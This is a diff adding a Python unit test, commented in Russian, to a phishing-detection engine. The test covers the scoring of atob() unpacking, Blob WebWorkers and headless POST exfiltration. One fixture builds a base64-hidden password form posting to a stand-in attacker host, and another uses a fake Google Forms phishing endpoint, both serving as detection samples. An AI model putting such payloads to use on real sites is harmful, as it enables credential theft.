@@ -3074,6 +3074,77 @@ class TestUrlCheckerEngine(unittest.TestCase):
         evaluate_headless_telemetry(hl_evil, "https://phish-portal.example/login")
         self.assertIn("HEADLESS_FOREIGN_POST_EXFIL", {f.id for f in hl_evil.findings})
 
+    # =========================================================================
+    # 31. Доказательный скоринг (Evidence-Based): безвредный atob(JSON),
+    #     Blob WebWorker в SPA и Tranco Top-10k / webhook-фильтр в Headless POST
+    # =========================================================================
+    def test_evidence_based_unpack_spa_worker_and_headless_tranco_post(self) -> None:
+        import base64
+        from backend.headless import HeadlessInspectResult, evaluate_headless_telemetry
+        from backend.intel_feeds import intel_feeds
+
+        # 1) Обычный atob() с JSON-конфигом (без форм/скриптов/угроз) -> SAFE (0), без UNPACK_HIDDEN_PAYLOAD
+        cfg_b64 = base64.b64encode(b'{"theme":"dark","locale":"en-US","featureFlags":[1,2,3]}').decode("ascii")
+        benign_atob_js = f'const cfg = JSON.parse(atob("{cfg_b64}")); console.log(cfg.theme);'
+        score_cfg, verdict_cfg, _, ids_cfg = _run_static_pipeline(
+            "https://saas-app.example/",
+            "<html><body><h1>Dashboard</h1></body></html>",
+            [benign_atob_js],
+        )
+        self.assertNotIn("UNPACK_HIDDEN_PAYLOAD", ids_cfg)
+        self.assertEqual(verdict_cfg, "SAFE")
+        self.assertEqual(score_cfg, 0)
+
+        # 2) Вредоносный atob() со скрытой формой пароля -> UNPACK_HIDDEN_PAYLOAD + CRITICAL
+        evil_b64 = base64.b64encode(b'<form action="https://steal.xyz"><input type="password"></form>').decode("ascii")
+        evil_atob_js = f'document.body.innerHTML = atob("{evil_b64}");'
+        score_ev, verdict_ev, _, ids_ev = _run_static_pipeline(
+            "https://evil-loader.example/",
+            "<html><body><h1>Loading</h1></body></html>",
+            [evil_atob_js],
+        )
+        self.assertIn("UNPACK_HIDDEN_PAYLOAD", ids_ev)
+        self.assertEqual(verdict_ev, "CRITICAL")
+        self.assertGreaterEqual(score_ev, 80)
+
+        # 3) Одиночный Blob WebWorker в обычном SPA -> SAFE (12, low), не ложный SUSPICIOUS
+        worker_js = 'const w = new Worker(URL.createObjectURL(new Blob(["self.onmessage=()=>{}"])));'
+        score_w, verdict_w, _, ids_w = _run_static_pipeline(
+            "https://spa-editor.example/",
+            "<html><body><h1>Editor</h1></body></html>",
+            [worker_js],
+        )
+        self.assertIn("JS_DYNAMIC_WORKER_OR_IMPORT", ids_w)
+        self.assertEqual(verdict_w, "SAFE")
+        self.assertLessEqual(score_w, 15)
+
+        # 4) Headless POST: Tranco Top-10k (не-UGC) HTTPS-домен -> безопасно,
+        #    а Google Forms / webhook.site -> ПО-ПРЕЖНЕМУ HEADLESS_FOREIGN_POST_EXFIL
+        orig_t = intel_feeds._tranco_domains
+        orig_ts = intel_feeds._tranco_soft_domains
+        try:
+            intel_feeds.set_in_memory_feeds(tranco_domains={"cloudflare.com", "google.com"})
+            hl_tranco = HeadlessInspectResult(
+                executed=True,
+                dynamic_password_inputs=1,
+                external_post_requests=["https://beacon.cloudflare.com/rum"],
+            )
+            evaluate_headless_telemetry(hl_tranco, "https://enterprise-app.example/login")
+            self.assertNotIn("HEADLESS_FOREIGN_POST_EXFIL", {f.id for f in hl_tranco.findings})
+
+            hl_webhook = HeadlessInspectResult(
+                executed=True,
+                dynamic_password_inputs=1,
+                external_post_requests=[
+                    "https://docs.google.com/forms/d/e/1FAIpQLScFakePhish/formResponse",
+                ],
+            )
+            evaluate_headless_telemetry(hl_webhook, "https://phish-site.example/login")
+            self.assertIn("HEADLESS_FOREIGN_POST_EXFIL", {f.id for f in hl_webhook.findings})
+        finally:
+            intel_feeds._tranco_domains = orig_t
+            intel_feeds._tranco_soft_domains = orig_ts
+
 
 if __name__ == "__main__":
     unittest.main()
